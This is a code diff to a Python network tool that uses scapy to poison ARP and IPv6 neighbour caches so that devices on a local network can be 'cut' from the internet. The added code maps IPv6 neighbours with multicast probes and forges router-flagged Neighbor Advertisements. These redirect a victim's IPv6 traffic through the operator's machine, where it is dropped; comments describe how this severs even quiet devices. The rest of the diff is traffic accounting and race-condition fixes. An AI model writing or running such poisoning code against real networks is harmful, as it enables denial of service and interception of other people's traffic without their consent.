@@ -37,8 +37,11 @@ try:
     from scapy.all import (
         ARP,
         Ether,
+        ICMPv6EchoRequest,
         ICMPv6ND_NA,
+        ICMPv6ND_RS,
         ICMPv6NDOptDstLLAddr,
+        ICMPv6NDOptSrcLLAddr,
         IP,
         IPv6,
         AsyncSniffer,
@@ -567,6 +570,12 @@ class Engine:
         # poisoned per address, unlike ARP where the IPv4 address is known.
         self._v6_by_mac: dict[str, set[str]] = {}
         self._mac_by_v6: dict[str, str] = {}
+        # Real link-local per MAC. Devices increasingly randomize their
+        # interface identifier (RFC 7217 / privacy), so the EUI-64 guess is
+        # wrong for them; the actual link-local is learned from the wire.
+        self._ll_by_mac: dict[str, str] = {}
+        self._gateway_ll = ""
+        self._v6_probing = False
         self._v6_lock = threading.Lock()
         self._buckets: dict[tuple[str, str], list[float]] = {}
         self._rate_lock = threading.Lock()
@@ -713,6 +722,9 @@ class Engine:
                     del self.hosts[ip]
                     self.active.discard(ip)
         self._save_state()
+        # Map IPv6 neighbours in the background so a cut can sever v6 the
+        # instant it is requested, without waiting to observe live traffic.
+        self._probe_v6_async()
 
     def deep_scan(self) -> None:
         self.scan(resolve_names=True, deep=True)
@@ -741,7 +753,73 @@ class Engine:
 
     # -- poisoning -----------------------------------------------------------
     def gateway_link_local(self) -> str:
-        return _eui64_link_local(self.cfg.gateway_mac)
+        # Prefer the router's real link-local once it has been observed; the
+        # IPv6 default route points at it, so it must be correct for a cut to
+        # bite. Fall back to the EUI-64 form until an advertisement is seen.
+        return self._gateway_ll or _eui64_link_local(self.cfg.gateway_mac)
+
+    def _victim_link_local(self, host: Host) -> str:
+        mac = host.mac.lower()
+        with self._v6_lock:
+            learned = self._ll_by_mac.get(mac)
+        return learned or _eui64_link_local(mac)
+
+    def _own_link_local(self) -> str:
+        """This machine's real IPv6 link-local, used as the source of our
+        discovery probes so neighbours actually answer them."""
+        try:
+            from scapy.all import in6_getifaddr
+
+            for addr, _scope, ifn in in6_getifaddr():
+                if ifn == self.cfg.iface and addr.lower().startswith("fe80"):
+                    return addr
+        except Exception:
+            pass
+        return _eui64_link_local(self.cfg.mac)
+
+    def _probe_v6(self, settle: float = 2.5) -> None:
+        """Actively map the IPv6 neighbourhood.
+
+        A quiet device never reveals its IPv6 addresses passively, so a cut
+        that waits for traffic would only ever drop its IPv4. Pinging the
+        all-nodes multicast makes every on-link host answer from its real
+        link-local, and a router solicitation pulls a fresh advertisement that
+        carries the router's link-local. The passive learner records both, so
+        this only has to send and wait briefly.
+        """
+        self._start_v6_learner()
+        own_ll = self._own_link_local()
+        if not own_ll:
+            return
+        try:
+            frames = [
+                Ether(dst="33:33:00:00:00:01", src=self.cfg.mac)
+                / IPv6(src=own_ll, dst="ff02::1", hlim=255)
+                / ICMPv6EchoRequest(),
+                Ether(dst="33:33:00:00:00:02", src=self.cfg.mac)
+                / IPv6(src=own_ll, dst="ff02::2", hlim=255)
+                / ICMPv6ND_RS()
+                / ICMPv6NDOptSrcLLAddr(lladdr=self.cfg.mac),
+            ]
+            self._send(frames)
+            self._stop.wait(settle)
+        except Exception as exc:
+            sys.stderr.write(f"IPv6 discovery unavailable: {exc}\n")
+
+    def _probe_v6_async(self) -> None:
+        """Run one discovery sweep in the background, never more than one at a
+        time, so repeated scans or a cut-all do not stack probes."""
+        if self._v6_probing or self._stop.is_set():
+            return
+        self._v6_probing = True
+
+        def job() -> None:
+            try:
+                self._probe_v6()
+            finally:
+                self._v6_probing = False
+
+        threading.Thread(target=job, daemon=True).start()
 
     def _host_macs(self) -> set[str]:
         with self._lock:
@@ -782,8 +860,15 @@ class Engine:
         if not mac or not addr:
             return
         low = addr.lower()
-        if low.startswith(("ff", "fe80", "::")):
-            return  # multicast or link-local: not needed for NDP poisoning
+        if low.startswith("fe80"):
+            # a real link-local: keep it so NDP can be poisoned against a
+            # device whose interface id is randomized (EUI-64 would be wrong)
+            with self._v6_lock:
+                self._ll_by_mac[mac] = low
+                self._mac_by_v6[low] = mac
+            return
+        if low.startswith(("ff", "::")):
+            return  # multicast / unspecified: not a poisoning target
         with self._v6_lock:
             self._v6_by_mac.setdefault(mac, set()).add(low)
             self._mac_by_v6[low] = mac
@@ -793,6 +878,15 @@ class Engine:
             return
         src_mac = packet[Ether].src.lower()
         dst_mac = packet[Ether].dst.lower()
+        src6 = str(packet[IPv6].src).lower()
+        # The router advertises (and routes) from its link-local. Capture it
+        # straight from the gateway's traffic so gateway_link_local() is exact.
+        if (
+            self.cfg.gateway_mac
+            and src_mac == self.cfg.gateway_mac.lower()
+            and src6.startswith("fe80")
+        ):
+            self._gateway_ll = src6
         known = self._host_macs()
         if src_mac in known:
             self._remember_v6(src_mac, packet[IPv6].src)
@@ -807,23 +901,32 @@ class Engine:
         host_mac = host.mac.lower()
         with self._v6_lock:
             addrs = sorted(self._v6_by_mac.get(host_mac, set()))
-        if not addrs:
+        victim_ll = self._victim_link_local(host)
+        if not victim_ll:
             return []
-        victim_ll = _eui64_link_local(host_mac)
         namac = cfg.mac.lower()
         gwmac = cfg.gateway_mac.lower()
         frames: list = []
-        # victim: the gateway's next-hop link-local now lives at our MAC
+        # Victim side: rewrite its neighbour entry for the router's link-local
+        # to our MAC. The IPv6 default route resolves off-link traffic through
+        # that link-local, so this alone steers everything the device sends to
+        # the internet onto us (where a hard cut drops it) -- no knowledge of
+        # the victim's own global addresses required, which is why a quiet
+        # device is now cut instead of staying on IPv6. R=1 marks us a router
+        # so stacks accept the override of a router entry.
         for dst6 in [victim_ll, *addrs]:
             if not dst6:
                 continue
             frames.append(
                 Ether(dst=host_mac, src=cfg.mac)
                 / IPv6(src=gw_ll, dst=dst6, hlim=255)
-                / ICMPv6ND_NA(tgt=gw_ll, R=0, S=0, O=1)
+                / ICMPv6ND_NA(tgt=gw_ll, R=1, S=0, O=1)
                 / ICMPv6NDOptDstLLAddr(lladdr=namac)
             )
-        # gateway: the victim's addresses now live at our MAC
+        # Gateway side: for every global address we have learned, tell the
+        # router it now lives at our MAC so the inbound direction is captured
+        # too. Without a learned address this half is skipped, but the upstream
+        # cut above is already enough to sever the host.
         for addr in addrs:
             frames.append(
                 Ether(dst=gwmac, src=cfg.mac)
@@ -841,18 +944,19 @@ class Engine:
         host_mac = host.mac.lower()
         with self._v6_lock:
             addrs = sorted(self._v6_by_mac.get(host_mac, set()))
-        if not addrs:
+        victim_ll = self._victim_link_local(host)
+        if not victim_ll:
             return []
-        victim_ll = _eui64_link_local(host_mac)
         gwmac = cfg.gateway_mac.lower()
         frames: list = []
+        # Put the router's real MAC back in the victim's neighbour cache.
         for dst6 in [victim_ll, *addrs]:
             if not dst6:
                 continue
             frames.append(
                 Ether(dst=host_mac, src=cfg.mac)
                 / IPv6(src=gw_ll, dst=dst6, hlim=255)
-                / ICMPv6ND_NA(tgt=gw_ll, R=0, S=0, O=1)
+                / ICMPv6ND_NA(tgt=gw_ll, R=1, S=0, O=1)
                 / ICMPv6NDOptDstLLAddr(lladdr=gwmac)
             )
         for addr in addrs:
@@ -1055,7 +1159,9 @@ class Engine:
         host.poisoned = True
         with self._lock:
             self.active.add(ip)
-        self._start_v6_learner()
+        # Learn this host's real IPv6 identity (link-local, globals) so the
+        # worker's next tick can steer its IPv6 onto us as well, not just v4.
+        self._probe_v6_async()
         self._send(self._poison_frames(host) * 3)
         return f"cut {ip} ({host.mac})"
 
@@ -1258,12 +1364,20 @@ class Engine:
                     host.rx += size
                 return
             if IPv6 in packet:
-                host = self.hosts.get(self._mac_by_v6.get(packet[IPv6].src, ""))
-                if not host and Ether in packet:
-                    mac = packet[Ether].src.lower()
-                    host = next((h for h in self.hosts.values() if h.mac.lower() == mac), None)
-                if host:
-                    host.tx += size
+                # Credit both directions to match the IPv4 branch, otherwise
+                # IPv6 downloads never show up in the per-host rate.
+                src_host = self.hosts.get(self._mac_by_v6.get(packet[IPv6].src, ""))
+                if not src_host and Ether in packet:
+                    smac = packet[Ether].src.lower()
+                    src_host = next((h for h in self.hosts.values() if h.mac.lower() == smac), None)
+                if src_host:
+                    src_host.tx += size
+                dst_host = self.hosts.get(self._mac_by_v6.get(packet[IPv6].dst, ""))
+                if not dst_host and Ether in packet:
+                    dmac = packet[Ether].dst.lower()
+                    dst_host = next((h for h in self.hosts.values() if h.mac.lower() == dmac), None)
+                if dst_host:
+                    dst_host.rx += size
 
     def reset_stats(self) -> None:
         with self._lock:
@@ -1408,19 +1522,25 @@ class Engine:
         layer = None
         if IP in packet:
             layer = packet[IP]
-            if layer.src in self.hosts:
-                host, direction = self.hosts[layer.src], "out"
-            elif layer.dst in self.hosts:
-                host, direction = self.hosts[layer.dst], "in"
+            # Resolve with .get, never "x in dict" then dict[x]: a concurrent
+            # scan() can delete the host between the test and the lookup and
+            # raise KeyError inside the sniffer callback.
+            host = self.hosts.get(layer.src)
+            if host is not None:
+                direction = "out"
+            else:
+                host = self.hosts.get(layer.dst)
+                direction = "in" if host is not None else ""
         elif IPv6 in packet:
             layer = packet[IPv6]
             with self._v6_lock:
                 src_ip = self._mac_by_v6.get(layer.src)
                 dst_ip = self._mac_by_v6.get(layer.dst)
-            if src_ip in self.hosts:
-                host, direction = self.hosts[src_ip], "out"
-            elif dst_ip in self.hosts:
-                host, direction = self.hosts[dst_ip], "in"
+            host = self.hosts.get(src_ip) if src_ip else None
+            if host is not None:
+                direction = "out"
+            elif dst_ip and self.hosts.get(dst_ip) is not None:
+                host, direction = self.hosts.get(dst_ip), "in"
             else:
                 # address not learned yet: fall back to the Ethernet MAC
                 host = self._host_by_mac(src_mac)
